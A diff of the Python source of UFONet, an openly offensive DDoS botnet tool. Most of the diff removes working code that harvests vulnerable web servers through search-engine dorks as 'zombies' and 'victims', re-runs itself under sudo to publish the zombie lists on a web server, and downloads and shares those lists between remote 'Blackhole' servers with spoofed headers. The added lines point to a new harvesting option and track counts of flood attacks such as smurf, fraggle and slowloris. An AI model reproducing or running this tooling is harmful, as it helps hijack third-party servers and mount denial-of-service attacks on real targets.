-                    print("\n[Info] [AI] You have [" + str(len(restored)) + " possible zombies] stored from a previous search...\n")
-                    if not self.options.forceyes:
-                        backup_reply = input("[AI] Do you want to resume it? (NOTE: If not, this DATA will be REMOVED) (Y/n)\n")
-                        print('-'*25)
-                    else:
-                        backup_reply = "Y"
-                    if backup_reply == "n" or backup_reply == "N":
-                        print("\n[Info] [AI] Removing data stored and starting a new search...\n")
-                        os.remove(self.humans_file)
-                        zombies_restored = 0 # flush zombies restored
-                        print('-'*25 + "\n")
-                    else:
-                        print("\n[Info] [AI] Restoring data and starting a new search...\n")
-                        print('-'*25 + "\n")
-                        for zombie in restored:
-                            zombies.append(zombie) # add previous data to zombies pool
-                total_restored = zombies_restored
-                if options.allengines:
-                    if options.ex_engine: # exclude some search engines manually
-                        exclude = options.ex_engine.split(",")
-                        for ex in exclude:
-                            ex = ex.lower()
-                            if ex in self.search_engines:
-                                if len(self.search_engines) == 1: # at least one should make it
-                                    pass
-                                else:
-                                    self.search_engines.remove(ex)
-                    for e in self.search_engines:
-                        engine = e
-                        print('='*44)
-                        print(("\n[AI] Searching for zombies using: ["+engine+ "] from a list of [Dorks]\n"))
-                        print('='*44 + '\n')
-                        self.options.engine = engine
-                        for dork in dorks:
-                            print('='*22)
-                            print("Dork:", dork)
-                            print('='*22 + '\n')
-                            try:
-                                dorked_zombies = self.search_zombies(dork, zombies) # AI mode
-                                for zombie in dorked_zombies:
-                                    if zombie not in zombies: # evade repetitions for zombies found
-                                        zombies.append(zombie)
-                                        if zombie+os.linesep not in restored: # only append new zombies found
-                                            with open(self.humans_file, "a") as f:
-                                                f.write(str(zombie+os.linesep))
-                                            f.close()
-                            except:
-                                if zombies: # backup new zombies found on exception
-                                    for zombie in zombies:
-                                        if zombie+os.linesep not in restored: # only append new zombies found
-                                            with open(self.humans_file, "a") as f:
-                                                f.write(str(zombie+os.linesep))
-                                            f.close()
-                else:
-                    if restored:
-                        print('='*44)
-                    print(("\n[AI] Searching for zombies using: ["+ engine+ "] from a list of [Dorks]\n"))
-                    print('='*44 + '\n')
-                    for dork in dorks:
-                        print('='*22)
-                        print("Dork:", dork)
-                        print('='*22 + '\n')
-                        try:
-                            dorked_zombies = self.search_zombies(dork, zombies) # AI mode
-                            if dorked_zombies != None:
-                                for zombie in dorked_zombies:
-                                    if zombie not in zombies: # evade repetitions for zombies found
-                                        zombies.append(zombie)
-                        except:
-                            if zombies: # backup new zombies found on exception
-                                for zombie in zombies:
-                                    if zombie+os.linesep not in restored: # only append new zombies found
-                                        with open(self.humans_file, "a") as f:
-                                            f.write(str(zombie+os.linesep))
-                                        f.close()
-                new_zombies = 0 # new zombies counter
-                f = open(self.zombies_file, 'r')
-                zz = f.readlines()
-                f.close()
-                zombies_found = []
-                for z in zombies:
-                    if z.endswith(os.linesep):
-                        z = z.replace(os.linesep, "")
-                    if z not in zz and z+os.linesep not in zz:
-                        new_zombies = new_zombies + 1
-                        zombies_found.append(z)
-                print('='*62)
-                print("\n- Victims found:", len(zombies_found), "\n")
-                print("    - Restored:", total_restored)
-                print("    - Dorked:", len(zombies_found) - total_restored, "\n")
-                print('-'*32)
-                print("\n- NEW possible zombies (NOT present in your army):", new_zombies, "\n")
-                print('='*62 + '\n')
-                if len(zombies_found) > 0:
-                    if not self.options.forceyes:
-                        check_backup_reply = input("[AI] Do you want to save the results for a future search? (Y/n)\n")
-                        print('-'*25)
-                    else:
-                        check_backup_reply = "Y"
-                    if check_backup_reply == "n" or check_backup_reply == "N":
-                        if os.path.isfile(self.humans_file):
-                            os.remove(self.humans_file) # remove search backup file (keeping love from shadows!)
-                        print("\n[Info] [AI] Temporal data correctly removed...\n")
-                    else:
-                        with open(self.humans_file, "w") as f:
-                            for z in zombies_found:
-                                if z.endswith(os.linesep):
-                                    z = z.replace(os.linesep, "")
-                                if z not in zz or z+os.linesep not in zz:
-                                    f.write(z+os.linesep)
-                        f.close()
-                        print("\n[Info] [AI] Correctly saved at: 'botnet/humans.txt'\n")
-                    print('-'*25 + "\n")
-                if new_zombies and new_zombies > 0:
-                    if not self.options.forceyes:
-                        check_url_link_reply = input("[AI] Do you want to check if NEW possible zombies are valid? (Y/n)\n")
-                        print('-'*25 + "\n")
-                    else:
-                        check_url_link_reply = "Y"
-                    if check_url_link_reply == "n" or check_url_link_reply == "N":
-                        print("[AI] "+self.exit_msg+"\n")
-                        pass
-                    else:
-                        print("\n" + '='*44)
-                        test = self.testing(zombies_found)
-                else:
-                    print("[Info] [AI] NOT any NEW possible zombies found! -> [Exiting!]\n")
-            except Exception:
-                print(("\n[Error] [AI] Something wrong searching using: "+engine+"\n"))
-
-        # auto-search for [Zombies] (dorks+all_engines+time -> to discover max new zombies)
-        if options.autosearch:
-            try:
-                dorks = self.extract_dorks()
-            except:
-                print("\n[Info] [AI] Not any dork present at: 'botnet/dorks.txt' -> [Aborting!]\n")
-                return
-            engines_list = list(self.search_engines)
-            if options.engine:
-                sel = options.engine.lower()
-                if sel in engines_list:
-                    engines_list = [sel]
-                else:
-                    print("\n[Info] [AI] Search engine '"+str(options.engine)+"' not supported -> [Using all engines!]\n")
-            if options.ex_engine:
-                for ex in options.ex_engine.split(","):
-                    ex = ex.lower().strip()
-                    if ex in engines_list and len(engines_list) > 1:
-                        engines_list.remove(ex)
-            stop_flag = False # use a flag to establish an end
-            try:
-                self.banner()
-                print("\n[AI] Searching automatically for [Zombies] (WARNING: this may take several time!)\n") 
-                print("[Info] Try to use CTRL+z (on shell) to STOP IT! ;-)\n")
-                print('-'*25 + "\n")
-                zombies_found = []
-                lz = open(self.zombies_file, 'r')
-                zombies_army = lz.readlines()
-                for zombie in zombies_army:
-                    zombies_found.append(zombie) # add zombies from army to the zombies found pool
-                lz.close()
-                if not os.path.exists(self.humans_file) == True:
-                    f = open(self.humans_file, 'w')
-                    f.close()
-                lf = open(self.humans_file, 'r')
-                restored = lf.readlines()
-                zombies_restored = len(restored)
-                lf.close()
-                if len(restored) > 0: 
-                    print("[Info] [AI] You have [" + str(len(restored)) + " possible zombies] stored from a previous search...\n")
-                    if not self.options.forceyes:
-                        backup_reply = input("[AI] Do you want to resume it? (NOTE: If not, this DATA will be REMOVED) (Y/n)\n")
-                        print('-'*25)
-                    else:
-                        backup_reply = "Y"
-                    if backup_reply == "n" or backup_reply == "N":
-                        print("\n[Info] [AI] Removing data stored and starting a new (auto)search...\n")
-                        os.remove(self.humans_file)
-                        zombies_restored = 0 # flush zombies restored
-                        print('-'*25 + "\n")
-                    else:
-                        print("\n[Info] [AI] Restoring data and starting a new (auto)search...\n")
-                        print('-'*25 + "\n")
-                        for zombie in restored:
-                            zombies_found.append(zombie) # add previous data to zombies found pool
-                total_restored = zombies_restored
-                while stop_flag == False:
-                    if not os.path.exists(self.humans_file) == True:
-                        f = open(self.humans_file, 'w')
-                        f.close()
-                    lf = open(self.humans_file, 'r') # read it on each iteration to update changes
-                    restored = lf.readlines()
-                    lf.close()
-                    zombies_restored = len(restored)
-                    for e in list(engines_list):
-                        zombies_counter = 0 # use it also as (engine) flag
-                        engine = e
-                        self.options.engine = engine
-                        print('='*44 + '\n')
-                        print(("[AI] Searching for zombies using: "+engine+'\n'))
-                        print('='*44 + '\n')
-                        for dork in dorks:
-                            print('='*22)
-                            print("Dork:", dork)
-                            print('='*22 + '\n')
-                            try:
-                                dorked_zombies = self.search_zombies(dork, zombies_found) # AI mode
-                                if dorked_zombies is None:
-                                    break
-                                for zombie in dorked_zombies:
-                                    if zombie not in zombies_found: # evade repetitions for zombies found
-                                        zombies_found.append(zombie)
-                                        if zombie+os.linesep not in restored: # only append new zombies found
-                                            with open(self.humans_file, "a") as f:
-                                                f.write(str(zombie+os.linesep))
-                                            f.close()
-                                        zombies_counter = zombies_counter + 1
-                            except:
-                                if zombies_found: # backup new zombies found on exception
-                                    for zombie in zombies_found:
-                                        if zombie+os.linesep not in restored: # only append new zombies found
-                                            with open(self.humans_file, "a") as f:
-                                                f.write(str(zombie+os.linesep))
-                                            f.close()
-                        if zombies_counter == 0:
-                            print("[Info] [AI] NOT more NEW victims found (by the moment) using: "+engine+" -> [Discarding!]\n")
-                            print('-'*25 + "\n")
-                            engines_list.remove(engine) # remove not more results engine from search engines list
-                            if not engines_list: # if search engines empty, call return-exit routine
-                                print("[Info] [AI] Search engines aren't providing more results -> [Exiting!]\n")
-                                print('-'*25 + "\n")
-                                stop_flag = True # exit flag up
-                new_zombies = 0 # new zombies counter
-                f = open(self.zombies_file, 'r')
-                zz = f.readlines()
-                f.close()
-                all_zombies_found = []
-                for z in zombies_found:
-                    if z.endswith(os.linesep):
-                        z = z.replace(os.linesep, "")
-                    if z not in zz and z+os.linesep not in zz:
-                        new_zombies = new_zombies + 1
-                        all_zombies_found.append(z)
-                print('='*62)
-                print("\n- Victims found:", len(all_zombies_found), "\n")
-                print("    - Restored:", total_restored)
-                print("    - Dorked:", len(all_zombies_found) - total_restored, "\n")
-                print('-'*32)
-                print("\n- NEW possible zombies (NOT present in your army):", new_zombies, "\n")
-                print('='*62 + '\n')
-                if len(zombies_found) > 0:
-                    if not self.options.forceyes:
-                        check_backup_reply = input("[AI] Do you want to save the results for a future search? (Y/n)\n")
-                        print('-'*25)
-                    else:
-                        check_backup_reply = "Y"
-                    if check_backup_reply == "n" or check_backup_reply == "N":
-                        if os.path.isfile(self.humans_file):
-                            os.remove(self.humans_file) # remove search backup file (keeping love from shadows!)
-                        print("\n[Info] [AI] Temporal data correctly removed...\n")
-                    else:
-                        with open(self.humans_file, "w") as f:
-                            for z in all_zombies_found:
-                                if z.endswith(os.linesep):
-                                    z = z.replace(os.linesep, "")
-                                if z not in zz or z+os.linesep not in zz:
-                                    f.write(z+os.linesep)
-                        f.close()
-                        print("\n[Info] [AI] Correctly saved at: 'botnet/humans.txt'\n")
-                    print('-'*25 + "\n")
-                if new_zombies and new_zombies > 0:
-                    if not self.options.forceyes:
-                        check_url_link_reply = input("[AI] Do you want to check if NEW possible zombies are valid? (Y/n)\n")
-                        print('-'*25 + "\n")
-                    else:
-                        check_url_link_reply = "Y"
-                    if check_url_link_reply == "n" or check_url_link_reply == "N":
-                        print("[AI] "+self.exit_msg+"\n")
-                        pass
-                    else:
-                        print("\n" + '='*44)
-                        test = self.testing(all_zombies_found)
-                else:
-                    print("[Info] [AI] NOT any NEW possible zombies found! -> [Exiting!]\n")
-            except Exception:
-                print ("[Error] [AI] Something wrong (auto)searching...\n")
 
         # test web 'zombie' servers -> show statistics
         if options.test: 
@@ -1729,7 +1111,7 @@ class UFONet(object):
                 zombies = [z for z in zombies if not _is_ph(z)]
                 if not zombies:
                     print("\n[Error] [AI] No real zombies in botnet/zombies.txt (file empty or only placeholders).")
-                    print("[Info] [AI] Populate it first: ./ufonet -s 'page.php?url='  (or --auto-search / --sd botnet/dorks.txt)")
+                    print("[Info] [AI] Populate it first: ./ufonet --harvest 'site.com'")
                     print("[Info] [AI] -> [Aborting!]\n")
                     sys.stdout.flush()
                     os._exit(0)
@@ -1870,218 +1252,6 @@ class UFONet(object):
             self.create_web_interface()
             return
 
-        # deploy data to share in [/var/www/ufonet]
-        if options.deploy:
-            self.banner()
-            euid = self.checkeuid()
-            if euid != 0:
-                print("\n[Info] [AI] [Control] [DEPLOY] (--deploy) not started as root...\n")
-                try:
-                    args = ['sudo', sys.executable] + sys.argv + [os.environ]
-                    os.execlpe('sudo', *args)
-                except:
-                    pass
-            try:
-                print("\n[AI] Trying to deploy data to share in: '"+self.warping_path+"'\n")
-                np = r''+self.warping_path+'' 
-                if not os.path.exists(np):
-                    os.makedirs(np)
-                    print("[AI] Created folder at: '"+self.warping_path+"'\n")
-                else:
-                    print("[AI] Path to folder: '"+self.warping_path+"' exists! -> [Passing!]\n")
-                from pathlib import Path # import pathlib
-                import shutil # import shutil
-                src = 'data/'
-                files=os.listdir(src)
-                print("[AI] GUI [Data] has been deployed...\n")
-                for fname in files:
-                    shutil.copy2(os.path.join(src,fname), self.warping_path)
-                    print("   - "+fname+" -> "+self.warping_path+"/"+fname)
-                    os.chmod(self.warping_path+"/"+fname, self.warping_folder_permissions)
-                print("")
-                src2 = 'botnet/'
-                files=os.listdir(src2)
-                print("[AI] CORE [Botnet] has been deployed...\n")
-                for fname in files:
-                    shutil.copy2(os.path.join(src2,fname), self.warping_path)
-                    if fname == 'zombies.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"abductions.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"abductions.txt.gz")
-                        os.chmod(self.warping_path+"/"+"abductions.txt.gz", self.warping_folder_permissions)
-                    if fname == 'aliens.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"troops.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"troops.txt.gz")
-                        os.chmod(self.warping_path+"/"+"troops.txt.gz", self.warping_folder_permissions)
-                    if fname == 'droids.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"robots.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"robots.txt.gz")
-                        os.chmod(self.warping_path+"/"+"robots.txt.gz", self.warping_folder_permissions)
-                    if fname == 'ucavs.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"drones.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"drones.txt.gz")
-                        os.chmod(self.warping_path+"/"+"drones.txt.gz", self.warping_folder_permissions)
-                    if fname == 'rpcs.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"reflectors.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"reflectors.txt.gz")
-                        os.chmod(self.warping_path+"/"+"reflectors.txt.gz", self.warping_folder_permissions)
-                    if fname == 'snmp.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"bosons.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"bosons.txt.gz")
-                        os.chmod(self.warping_path+"/"+"bosons.txt.gz", self.warping_folder_permissions)
-                    if fname == 'ntp.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"crystals.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"crystals.txt.gz")
-                        os.chmod(self.warping_path+"/"+"crystals.txt.gz", self.warping_folder_permissions)
-                    if fname == 'dns.txt':
-                        in_file = self.warping_path+"/"+fname
-                        in_data = open(in_file, "rb").read()
-                        out_gz = self.warping_path+"/"+"warps.txt.gz"
-                        gzf = gzip.open(out_gz, "wb")
-                        gzf.write(in_data)
-                        gzf.close()
-                        os.unlink(in_file)
-                        print("   - "+fname+" -> "+self.warping_path+"/"+"warps.txt.gz")
-                        os.chmod(self.warping_path+"/"+"warps.txt.gz", self.warping_folder_permissions)
-                    if fname == 'dorks.txt':
-                        print("   - "+fname+" -> "+self.warping_path+"/"+fname)
-                        os.chmod(self.warping_path+"/"+fname, self.warping_folder_permissions)
-                print("")
-                print("[AI] [Info] [Control] [DEPLOY] Files are ready to be shared with other 'motherships'...\n\n[AI] [Info] [DEPLOY] Other requirements:\n")
-                print("   - 1) Setup web server (apache, nginx...)")
-                print("   - 2) Make your web server accessible from the Internet (NAT/VPS) <-> ex: 'http(s)://<your ip>/ufonet/'")
-                print("     - 3a) Start [Blackhole] with: './ufonet --blackhole' (or python3 ufonet --blackhole &)")
-                print("     - 3b) Start [Grider] with: './ufonet --grider' (or python3 ufonet --grider &)")
-                print("   - 4) Share your IP on the sneaknet! (ex: SHIP.RADAR) ;-)")
-                print("")
-            except Exception as e:
-                print("[Error] "+str(e))
-                print("\n[AI] Something was wrong deploying in: '/var/www/ufonet'... -> [Aborting!]\n")
-
-        # generate [Blackhole] server to share [Zombies]
-        if options.blackhole:
-            self.banner()
-            try:
-                blackhole_lib = os.path.abspath(os.path.join('core/tools')) # add [Blackhole] lib
-                sys.path.append(blackhole_lib)
-                from core.tools.blackhole import BlackHole
-                print("\n[AI] Initiating void generation sequence...\n")
-                print('='*22 + '\n')
-                app = BlackHole()
-                app.start()
-                while True: time.sleep(1)
-            except KeyboardInterrupt:
-                print("\n[AI] Terminating void generation sequence...\n")
-                app.collapse()
-            except Exception as e:
-                print("[Error] "+str(e)) 
-                print("\n[AI] Something was wrong generating [Blackhole]... -> [Aborting!]\n")
-
-        # create [Grider] server to share [Stats/Wargames/Messages]
-        if options.grider:
-            self.banner()
-            try:
-                grider_lib = os.path.abspath(os.path.join('core/tools')) # add [Grider] lib
-                sys.path.append(grider_lib)
-                from core.tools.grider import Grider
-                print("\n[AI] Initiating void generation sequence...\n")
-                print('='*22 + '\n')
-                app = Grider()
-                app.start()
-                while True: time.sleep(1)
-            except KeyboardInterrupt:
-                print("\n[AI] Terminating void generation sequence...\n")
-                app.collapse()
-            except Exception as e:
-                print("[Error] "+str(e))
-                print("\n[AI] Something was wrong generating [Grider]... -> [Aborting!]\n")
-
-        # download list of [Zombies] from a [Blackhole] IP
-        if options.dip is not None:
-            options.download = True
-            self.blackhole = options.dip
-
-        # upload list of [Zombies] to a [Blackhole] IP
-        if options.upip is not None:
-            options.upload = True
-            self.blackhole = options.upip
-
-        # download list of [Zombies] from Community nodes (Radar) [02/02/2022 OK!]
-        if options.download_nodes:
-            try:
-                self.banner()
-                print("\n[AI] Downloading list of [Zombies] from [Radar] [Blackhole] [Nodes] ...\n")
-                print('='*22 + '\n')
-                download_nodes_list = self.downloading_nodes_list()
-            except Exception as e:
-                print ("[Error] [AI] Something wrong downloading! -> [Exiting!]\n")
-                return
-
-        # download/upload from/to a user-provided IP (kept; --up-to / --down-from)
-        if getattr(options, 'download', False):
-            try:
-                self.banner()
-                print(("\n[AI] Downloading list of [Zombies] from [Private] server: "+self.blackhole+" ...\n"))
-                print('='*22 + '\n')
-                download_list = self.downloading_list()
-            except Exception as e:
-                print("[Error] [AI] Something wrong downloading! -> [Exiting!]\n")
-                return
-
-        if getattr(options, 'upload', False):
-            try:
-                self.banner()
-                print(("\n[AI] Uploading list of [Zombies] to [Private] server: "+self.blackhole+" ...\n"))
-                print('='*22 + '\n')
-                upload_list = self.uploading_list()
-            except Exception as e:
-                print(("[Error] [AI] Something wrong uploading! "+str(e)+" -> [Exiting!]\n"))
-                if DEBUG == True:
-                    traceback.print_exc()
-                return
-                return #sys.exit(2)
-
     # starting new zombie thread
     def connect_zombies(self, zombie):
         max_alive = (self.options.threads or 5) + 50
@@ -2216,12 +1386,17 @@ class UFONet(object):
         return self.total_botnet
 
     def update_flying_stats(self):
-        if not os.path.exists(self.mothership_stats_file) == True: # create data when no stats file (first time used)
+        data = None
+        if os.path.exists(self.mothership_stats_file):
+            try:
+                with open(self.mothership_stats_file, "r") as stats_json_file:
+                    data = json.load(stats_json_file)
+            except (ValueError, OSError):
+                data = None
+        if not isinstance(data, dict):
+            data = {"flying": "0", "missions": "0", "scanner": "0", "transferred": "0", "max_chargo": "0", "completed": "0", "loic": "0", "loris": "0", "ufosyn": "0", "spray": "0", "smurf": "0", "fraggle": "0", "xmas": "0", "ufoack": "0", "uforst": "0", "droper": "0", "overlap": "0", "pinger": "0", "ufoudp": "0", "nuke": "0", "tachyon": "0", "monlist": "0", "sniper": "0", "crashed": "0"}
             with open(self.mothership_stats_file, "w") as f:
-                json.dump({"flying": "0", "missions": "0", "scanner": "0", "transferred": "0", "max_chargo": "0", "completed": "0", "loic": "0", "loris": "0", "ufosyn": "0", "spray": "0", "smurf": "0", "fraggle": "0", "xmas": "0", "ufoack": "0", "uforst": "0", "droper": "0", "overlap": "0", "pinger": "0", "ufoudp": "0", "nuke": "0", "tachyon": "0", "monlist": "0", "sniper": "0", "crashed": "0"}, f, indent=4) # starting reset
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
+                json.dump(data, f, indent=4)
         aflying = data["flying"]
         aflying = str(int(aflying) + 1) # add new flying time
         data["flying"] = aflying
@@ -2269,17 +1444,6 @@ class UFONet(object):
         scanner = data["scanner"]
         scanner = str(int(scanner) + int(num)) # add new zombies found by dorking to mothership stats
         data["scanner"] = scanner
-        stats_json_file = open(self.mothership_stats_file, "w+")
-        stats_json_file.write(json.dumps(data))
-        stats_json_file.close()
-
-    def update_transferred_stats(self, num):
-        stats_json_file = open(self.mothership_stats_file, "r")
-        data = json.load(stats_json_file)
-        stats_json_file.close()
-        transferred = data["transferred"]
-        transferred = str(int(transferred) + int(num)) # add new zombies found by downloading via blackholes to mothership stats
-        data["transferred"] = transferred
         stats_json_file = open(self.mothership_stats_file, "w+")
         stats_json_file.write(json.dumps(data))
         stats_json_file.close()
@@ -2502,1740 +1666,11 @@ class UFONet(object):
         stats_json_file.write(json.dumps(data))
         stats_json_file.close()
 
-    def uploading_list(self):
-        from io import BytesIO
-        self.user_agent = random.choice(self.agents).strip() # shuffle user-agent
-        headers = {'User-Agent' : self.user_agent, 'Referer' : self.referer} # set fake user-agent and referer
-        abductions = "botnet/abductions.txt.gz"
-        troops = "botnet/troops.txt.gz"
-        robots = "botnet/robots.txt.gz"
-        drones = "botnet/drones.txt.gz"
-        reflectors = "botnet/reflectors.txt.gz"
-        crystals = "botnet/crystals.txt.gz"
-        warps = "botnet/warps.txt.gz"
-        bosons = "botnet/bosons.txt.gz"
-        if self.options.timeout: # set timeout
-            try:
-                timeout = int(self.options.timeout)
-            except:
-                timeout = 5 
-        else:
-            timeout = 5
-        if timeout < 1:
-            timeout = 5 
-        try:
-            print("[AI] Checking integrity of [Blackhole]: "+self.blackhole+"\n")
-            if self.options.forcessl:
-                if self.options.proxy: # set proxy
-                    self.proxy_transport(options.proxy)
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/abductions.txt.gz', None, headers)
-                abductions_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/troops.txt.gz', None, headers)
-                troops_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/robots.txt.gz', None, headers)
-                robots_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/drones.txt.gz', None, headers)
-                drones_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/reflectors.txt.gz', None, headers)
-                reflectors_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/crystals.txt.gz', None, headers)
-                crystals_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/warps.txt.gz', None, headers)
-                warps_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('https://'+self.blackhole+'/ufonet/bosons.txt.gz', None, headers)
-                bosons_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-            else:
-                if self.options.proxy: # set proxy
-                    self.proxy_transport(options.proxy)
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/abductions.txt.gz', None, headers)
-                abductions_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/troops.txt.gz', None, headers)
-                troops_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/robots.txt.gz', None, headers)
-                robots_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/drones.txt.gz', None, headers)
-                drones_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/reflectors.txt.gz', None, headers)
-                reflectors_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/crystals.txt.gz', None, headers)
-                crystals_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/warps.txt.gz', None, headers)
-                warps_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-                req = urllib.request.Request('http://'+self.blackhole+'/ufonet/bosons.txt.gz', None, headers)
-                bosons_reply = urllib.request.urlopen(req, context=self.ctx, timeout=timeout).read()
-            if abductions_reply == "" and troops_reply == "" and robots_reply == "" and drones_reply == "" and reflectors_reply == "" and crystals_reply == "" and warps_reply == "" and bosons_reply == "":
-                print("[AI] [Control] [Blackhole] [Server] Reply: [VORTEX FAILED!]")
-                print('-'*12 + '\n')
-                print("[Error] [AI] Unable to upload list of [Zombies] to this [Blackhole] [Server] -> [Exiting!]\n")
-                return
-            print("[AI] [Control] [Blackhole] [Server] Reply: [VORTEX READY!] ;-)")
-            f_in_abductions = gzip.open(BytesIO(abductions_reply), 'rb')
-            f_out_abductions = open('botnet/abductions.txt', 'wb')
-            f_out_abductions.write(f_in_abductions.read())
-            f_in_abductions.close()
-            f_out_abductions.close()
-            num_zombies = 0
-            with open('botnet/abductions.txt') as f:
-                for _ in f:
-                    num_zombies = num_zombies + 1
-            print("\n[Info] [Blackhole] Total [Zombies]: "+ str(num_zombies))
-            f_in_robots = gzip.open(BytesIO(robots_reply), 'rb')
-            f_out_robots = open('botnet/robots.txt', 'wb')
-            f_out_robots.write(f_in_robots.read())
-            f_in_robots.close()
-            f_out_robots.close()
-            num_robots = 0
-            with open('botnet/robots.txt') as f:
-                for _ in f:
-                    num_robots = num_robots + 1
-            print("[Info] [Blackhole] Total [Droids] : "+ str(num_robots))
-            f_in_troops = gzip.open(BytesIO(troops_reply), 'rb')
-            f_out_troops = open('botnet/troops.txt', 'wb')
-            f_out_troops.write(f_in_troops.read())
-            f_in_troops.close()
-            f_out_troops.close()
-            num_aliens = 0
-            with open('botnet/aliens.txt') as f:
-                for _ in f:
-                    num_aliens = num_aliens + 1
-            print("[Info] [Blackhole] Total [Aliens] : "+ str(num_aliens))
-            f_in_drones = gzip.open(BytesIO(drones_reply), 'rb')
-            f_out_drones = open('botnet/drones.txt', 'wb')
-            f_out_drones.write(f_in_drones.read())
-            f_in_drones.close()
-            f_out_drones.close()
-            num_drones = 0
-            with open('botnet/drones.txt') as f:
-                for _ in f:
-                    num_drones = num_drones + 1
-            print("[Info] [Blackhole] Total [UCAVs]  : "+ str(num_drones))
-            f_in_reflectors = gzip.open(BytesIO(reflectors_reply), 'rb')
-            f_out_reflectors = open('botnet/reflectors.txt', 'wb')
-            f_out_reflectors.write(f_in_reflectors.read())
-            f_in_reflectors.close()
-            f_out_reflectors.close()
-            num_reflectors = 0
-            with open('botnet/reflectors.txt') as f:
-                for _ in f:
-                    num_reflectors = num_reflectors + 1
-            print("[Info] [Blackhole] Total [X-RPCs] : "+ str(num_reflectors))
-            f_in_crystals = gzip.open(BytesIO(crystals_reply), 'rb')
-            f_out_crystals = open('botnet/crystals.txt', 'wb')
-            f_out_crystals.write(f_in_crystals.read())
-            f_in_crystals.close()
-            f_out_crystals.close()
-            num_crystals = 0
-            with open('botnet/crystals.txt') as f:
-                for _ in f:
-                    num_crystals = num_crystals + 1
-            print("[Info] [Blackhole] Total [NTPs]   : "+ str(num_crystals))
-            f_in_warps = gzip.open(BytesIO(warps_reply), 'rb')
-            f_out_warps = open('botnet/warps.txt', 'wb')
-            f_out_warps.write(f_in_warps.read())
-            f_in_warps.close()
-            f_out_warps.close()
-            num_warps = 0
-            with open('botnet/warps.txt') as f:
-                for _ in f:
-                    num_warps = num_warps + 1
-            print("[Info] [Blackhole] Total [DNSs]   : "+ str(num_warps))
-            f_in_bosons = gzip.open(BytesIO(bosons_reply), 'rb')
-            f_out_bosons = open('botnet/bosons.txt', 'wb')
-            f_out_bosons.write(f_in_bosons.read())
-            f_in_bosons.close()
-            f_out_bosons.close()
-            num_bosons = 0
-            with open('botnet/bosons.txt') as f:
-                for _ in f:
-                    num_bosons = num_bosons + 1
-            print("[Info] [Blackhole] Total [SNMPs]  : "+ str(num_bosons))
-            print('-'*12 + '\n')
-            if not self.options.forceyes:
-                update_reply = input("[AI] Do you want to merge ONLY the new [Zombies] into [Blackhole]? (Y/n)")
-                print('-'*25)
-            else:
-                update_reply = "Y"
-            if update_reply == "n" or update_reply == "N":
-                os.remove('botnet/abductions.txt') # remove abductions file
